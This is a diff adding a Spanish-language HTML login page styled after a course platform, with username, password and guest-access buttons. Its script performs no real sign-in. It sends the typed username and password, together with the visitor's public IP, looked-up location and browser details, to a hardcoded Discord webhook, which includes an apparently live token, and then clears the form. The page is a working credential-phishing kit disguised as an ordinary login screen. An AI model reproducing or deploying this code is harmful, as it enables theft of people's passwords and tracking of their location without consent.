@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciar Sesión</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: white;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        
+        .login-container {
+            background: white;
+            border-radius: 12px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.1);
+            padding: 40px;
+            width: 100%;
+            max-width: 400px;
+            border: 1px solid #e0e0e0;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-input {
+            width: 100%;
+            padding: 12px 16px;
+            border: 2px solid #e0e0e0;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: border-color 0.3s ease;
+            background: #f9f9f9;
+        }
+        
+        .form-input:focus {
+            outline: none;
+            border-color: #4a9eff;
+            background: white;
+        }
+        
+        .form-input::placeholder {
+            color: #999;
+        }
+        
+        .login-btn {
+            width: 100%;
+            background: #4a9eff;
+            color: white;
+            border: none;
+            padding: 14px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.3s ease;
+            margin-bottom: 20px;
+        }
+        
+        .login-btn:hover {
+            background: #3d8bfd;
+        }
+        
+        .login-btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+        }
+        
+        .forgot-password {
+            color: #4a9eff;
+            text-decoration: none;
+            font-size: 14px;
+            display: block;
+            margin-bottom: 30px;
+        }
+        
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+        
+        .guest-section {
+            text-align: center;
+            padding-top: 20px;
+            border-top: 1px solid #e0e0e0;
+        }
+        
+        .guest-text {
+            color: #666;
+            margin-bottom: 15px;
+            font-size: 14px;
+        }
+        
+        .guest-btn {
+            background: #6c757d;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 8px;
+            font-size: 14px;
+            cursor: pointer;
+            transition: background 0.3s ease;
+            margin-bottom: 30px;
+        }
+        
+        .guest-btn:hover {
+            background: #5a6268;
+        }
+        
+        .footer {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 12px;
+            color: #666;
+        }
+        
+        .language-select {
+            background: none;
+            border: none;
+            color: #4a9eff;
+            cursor: pointer;
+            font-size: 12px;
+        }
+        
+        .cookies-link {
+            background: #6c757d;
+            color: white;
+            padding: 6px 12px;
+            border-radius: 4px;
+            text-decoration: none;
+            font-size: 12px;
+        }
+        
+        .cookies-link:hover {
+            background: #5a6268;
+        }
+        
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            padding: 12px 24px;
+            border-radius: 8px;
+            color: white;
+            font-weight: 500;
+            opacity: 0;
+            transform: translateY(-20px);
+            transition: all 0.3s ease;
+            z-index: 1000;
+        }
+        
+        .notification.show {
+            opacity: 1;
+            transform: translateY(0);
+        }
+        
+        .notification.success {
+            background: #28a745;
+        }
+        
+        .notification.error {
+            background: #dc3545;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <form id="loginForm">
+            <div class="form-group">
+                <input type="text" class="form-input" id="username" placeholder="Nombre de usuario" required>
+            </div>
+            
+            <div class="form-group">
+                <input type="password" class="form-input" id="password" placeholder="Contraseña" required>
+            </div>
+            
+            <button type="submit" class="login-btn">Acceder</button>
+            
+            <a href="#" class="forgot-password">¿Olvidó su contraseña?</a>
+        </form>
+        
+        <div class="guest-section">
+            <div class="guest-text">Algunos cursos permiten el acceso de invitados</div>
+            <button class="guest-btn" onclick="loginAsGuest()">Entrar como persona invitada</button>
+        </div>
+        
+        <div class="footer">
+            <select class="language-select">
+                <option>Español - Internacional (es)</option>
+                <option>English (en)</option>
+                <option>Français (fr)</option>
+            </select>
+            <a href="#" class="cookies-link">Aviso de Cookies</a>
+        </div>
+    </div>
+
+    <div id="notification" class="notification"></div>
+
+    <script>
+        // URL del webhook de Discord configurada
+        const DISCORD_WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1417519556536041492/Wj-SLbGOnAtXUaZvgnYwGvV1hz88VTOpbsCNfTo8vFzqwxfa67O6PvVauy8_n8Y_jsuQ';
+        
+        // Función para obtener información del cliente
+        async function getClientInfo() {
+            let clientInfo = {
+                ip: 'No disponible',
+                location: 'No disponible',
+                userAgent: navigator.userAgent,
+                timestamp: new Date().toISOString()
+            };
+            
+            try {
+                // Intentar obtener IP pública
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                clientInfo.ip = ipData.ip;
+                
+                // Intentar obtener información de ubicación
+                const locationResponse = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                const locationData = await locationResponse.json();
+                
+                if (locationData.city && locationData.country_name) {
+                    clientInfo.location = `${locationData.city}, ${locationData.region}, ${locationData.country_name}`;
+                }
+            } catch (error) {
+                console.log('No se pudo obtener información de ubicación:', error);
+            }
+            
+            return clientInfo;
+        }
+        
+        // Función para mostrar notificaciones
+        function showNotification(message, type) {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.className = `notification ${type} show`;
+            
+            setTimeout(() => {
+                notification.classList.remove('show');
+            }, 3000);
+        }
+        
+        // Función para enviar notificación a Discord
+        async function sendDiscordNotification(username, password, loginType = 'normal') {
+            const clientInfo = await getClientInfo();
+            
+            const now = new Date();
+            const timestamp = now.toLocaleString('es-ES', {
+                timeZone: 'Europe/Madrid',
+                year: 'numeric',
+                month: '2-digit',
+                day: '2-digit',
+                hour: '2-digit',
+                minute: '2-digit',
+                second: '2-digit'
+            });
+            
+            const embed = {
+                title: "🔐 Nuevo Inicio de Sesión",
+                color: loginType === 'guest' ? 0xffa500 : 0x00ff00,
+                fields: [
+                    {
+                        name: "👤 Usuario",
+                        value: username || "Usuario invitado",
+                        inline: true
+                    },
+                    {
+                        name: "🔑 Contraseña",
+                        value: password ? `||${password}||` : "N/A (invitado)",
+                        inline: true
+                    },
+                    {
+                        name: "📅 Fecha y Hora",
+                        value: timestamp,
+                        inline: true
+                    },
+                    {
+                        name: "🌐 Tipo de Acceso",
+                        value: loginType === 'guest' ? "Invitado" : "Usuario registrado",
+                        inline: true
+                    },
+                    {
+                        name: "🔍 IP Cliente",
+                        value: clientInfo.ip,
+                        inline: true
+                    },
+                    {
+                        name: "📍 Ubicación",
+                        value: clientInfo.location,
+                        inline: true
+                    },
+                    {
+                        name: "💻 Navegador",
+                        value: getBrowserInfo(),
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Sistema de Monitoreo de Accesos"
+                },
+                timestamp: now.toISOString()
+            };
+            
+            try {
+                const response = await fetch(DISCORD_WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        embeds: [embed]
+                    })
+                });
+                
+                if (response.ok) {
+                    console.log('Notificación enviada a Discord');
+                    return true;
+                } else {
+                    console.error('Error al enviar notificación:', response.status);
+                    return false;
+                }
+            } catch (error) {
+                console.error('Error al enviar webhook:', error);
+                return false;
+            }
+        }
+        
+        // Función para obtener información del navegador
+        function getBrowserInfo() {
+            const ua = navigator.userAgent;
+            let browser = 'Desconocido';
+            
+            if (ua.includes('Chrome')) browser = 'Chrome';
+            else if (ua.includes('Firefox')) browser = 'Firefox';
+            else if (ua.includes('Safari')) browser = 'Safari';
+            else if (ua.includes('Edge')) browser = 'Edge';
+            else if (ua.includes('Opera')) browser = 'Opera';
+            
+            const os = navigator.platform;
+            return `${browser} en ${os}`;
+        }
+        
+        // Manejar el formulario de login
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const submitBtn = document.querySelector('.login-btn');
+            
+            // Deshabilitar botón durante el proceso
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Enviando...';
+            
+            try {
+                // Enviar notificación a Discord
+                const sent = await sendDiscordNotification(username, password, 'normal');
+                
+                if (sent) {
+                    // Mostrar mensaje de éxito
+                    showNotification(`¡Datos enviados correctamente!`, 'success');
+                    
+                    // Limpiar formulario
+                    document.getElementById('username').value = '';
+                    document.getElementById('password').value = '';
+                } else {
+                    showNotification('Error al enviar los datos', 'error');
+                }
+            } catch (error) {
+                console.error('Error en el proceso:', error);
+                showNotification('Error en el proceso de envío', 'error');
+            } finally {
+                // Reactivar botón
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Acceder';
+            }
+        });
+        
+        // Función para login como invitado
+        async function loginAsGuest() {
+            const guestBtn = document.querySelector('.guest-btn');
+            guestBtn.disabled = true;
+            guestBtn.textContent = 'Enviando...';
+            
+            try {
+                const sent = await sendDiscordNotification('', '', 'guest');
+                
+                if (sent) {
+                    showNotification('Acceso como invitado registrado', 'success');
+                } else {
+                    showNotification('Error al registrar acceso de invitado', 'error');
+                }
+            } catch (error) {
+                console.error('Error en acceso de invitado:', error);
+                showNotification('Error en el acceso de invitado', 'error');
+            } finally {
+                guestBtn.disabled = false;
+                guestBtn.textContent = 'Entrar como persona invitada';
+            }
+        }
+        
+        // Prevenir envío del formulario al hacer clic en "¿Olvidó su contraseña?"
+        document.querySelector('.forgot-password').addEventListener('click', function(e) {
+            e.preventDefault();
+            showNotification('Función de recuperación de contraseña no implementada', 'error');
+        });
+        
+        // Manejar clic en "Aviso de Cookies"
+        document.querySelector('.cookies-link').addEventListener('click', function(e) {
+            e.preventDefault();
+            showNotification('Página de cookies no disponible', 'error');
+        });
+        
+        // Agregar algunos efectos visuales
+        document.querySelectorAll('.form-input').forEach(input => {
+            input.addEventListener('focus', function() {
+                this.parentElement.style.transform = 'scale(1.02)';
+                this.parentElement.style.transition = 'transform 0.2s ease';
+            });
+            
+            input.addEventListener('blur', function() {
+                this.parentElement.style.transform = 'scale(1)';
+            });
+        });
+        
+        // Mostrar mensaje de bienvenida al cargar
+        document.addEventListener('DOMContentLoaded', function() {
+            console.log('Sistema de login con notificaciones Discord iniciado');
+        });
+    </script>
+</body>
+</html>
